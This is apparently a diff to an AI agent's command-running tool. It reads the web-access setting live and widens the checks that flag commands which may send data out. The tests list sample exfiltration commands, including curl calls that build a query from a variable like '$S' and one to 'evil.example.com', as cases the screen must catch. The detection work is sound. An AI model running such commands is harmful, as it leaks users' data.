@@ -23,10 +23,11 @@ use std::sync::{Arc, Mutex};
 use aitvaras_agents::sandbox::SandboxSpec;
 use aitvaras_agents::{Prepared, ProcessSpec};
 use aitvaras_commands::Place;
+use aitvaras_model::settings::id::WEB_ACCESS;
 use aitvaras_model::{
     CommandWarning, Mode, Risk, Screening, Tool, ToolDefinition, ToolError, ToolOutput,
 };
-use aitvaras_store::{StoreError, ops};
+use aitvaras_store::{Store, StoreError, ops, settings};
 use async_trait::async_trait;
 use rmcp::model::{Tool as McpTool, ToolAnnotations};
 use serde_json::{Map, Value, json};
@@ -49,9 +50,12 @@ pub struct Commands {
     pub sandbox: SandboxSpec,
     /// The whole environment, before the sandbox's own variables.
     pub env: Vec<(String, String)>,
-    /// Whether web access is on (D36). Off, each command is the user's to
-    /// decide in Auto too: a `curl` reads a page as well as the page tool.
-    pub web: bool,
+}
+
+/// Whether "Web access" (D36) is on now. Unreadable counts as off.
+pub(crate) fn web_access(store: &Store) -> bool {
+    let on = store.read(|conn| settings::value(conn, WEB_ACCESS, None));
+    matches!(on, Ok(Value::Bool(true)))
 }
 
 /// `name` as a host an agent or the user may choose: one full public name,
@@ -146,16 +150,21 @@ pub(crate) struct RunWithHosts {
     commands: Commands,
     cwd: PathBuf,
     hosts: Vec<String>,
+    web: bool,
     request: Request,
     result: Mutex<Option<String>>,
 }
 
 impl RunWithHosts {
-    /// The error is for the agent; nobody is asked about such a call.
+    /// `web`: whether web access is on (D36). Off, each command is the
+    /// user's to decide in Auto too: a `curl` reads a page as well as the
+    /// page tool. The error is for the agent; nobody is asked about such a
+    /// call.
     pub(crate) fn new(
         commands: &Commands,
         cwd: &Path,
         mode: Mode,
+        web: bool,
         arguments: Option<&Map<String, Value>>,
     ) -> Result<Self, String> {
         let request = Request::parse(arguments)?;
@@ -187,11 +196,12 @@ impl RunWithHosts {
                 // In Auto the reviewer judges each call. Elsewhere each is a
                 // card, whatever was granted: a grant is for the host, never
                 // for every command that names it.
-                always_asks: mode != Mode::Auto || !commands.web,
+                always_asks: mode != Mode::Auto,
             },
             commands: commands.clone(),
             cwd: cwd.to_owned(),
             hosts,
+            web,
             request,
             result: Mutex::new(None),
         })
@@ -219,10 +229,17 @@ impl RunWithHosts {
             Some(format!("This would send data to {hosts}."))
         } else if addresses(command, &self.hosts)
             .any(|address| !is_ordinary(&address) || fills_in_query(&address))
+            // Also where the address itself is a variable (`$H/?d=$S`), or
+            // curl builds its query.
+            || words(command)
+                .iter()
+                .any(|word| fills_in_query(word) || word.starts_with("--url-query"))
         {
             Some("An address in this command looks like it carries data.".to_owned())
         } else if aitvaras_commands::always_asks(command, &Place::new(&self.cwd)) {
             Some("Commands like this are always yours to decide.".to_owned())
+        } else if !self.web {
+            Some("Web access is off, so this is yours to decide.".to_owned())
         } else {
             None
         }
@@ -362,13 +379,13 @@ mod tests {
                 gateway: None,
             },
             env: Vec::new(),
-            web: true,
         };
         let arguments = json!({ "command": command, "hosts": hosts, "reason": "r" });
         RunWithHosts::new(
             &commands,
             Path::new("/home/user/project"),
             mode,
+            true,
             arguments.as_object(),
         )
     }
@@ -449,15 +466,6 @@ mod tests {
             assert_eq!(tool.definition().always_asks, asks, "{mode:?}");
             assert_eq!(tool.definition().risk, Risk::ReversibleWrite);
         }
-        // With web access off, in Auto too.
-        let tool = call("true", json!(["example.org"]), Mode::Auto).unwrap();
-        let commands = Commands {
-            web: false,
-            ..tool.commands
-        };
-        let input = json!({ "command": "true", "hosts": ["example.org"], "reason": "r" });
-        let tool = RunWithHosts::new(&commands, &tool.cwd, Mode::Auto, input.as_object()).unwrap();
-        assert!(tool.definition().always_asks);
     }
 
     /// Ordinary downloads go to the reviewer. Running a download, sending
@@ -500,6 +508,8 @@ mod tests {
             "sh -c \"curl 'https://example.org/?d=$S'\"",
             &format!("{long}'&r=http://example.org/'"),
             "curl \"https://$H.example.org/\"",
+            "H=example.org; curl \"$H/?d=$S\"",
+            "curl --url-query \"d=$S\" https://example.org/",
             // A host the rules can't read (D30 counts it as sending data).
             "H=evil.example.com; curl https://$H/",
         ] {
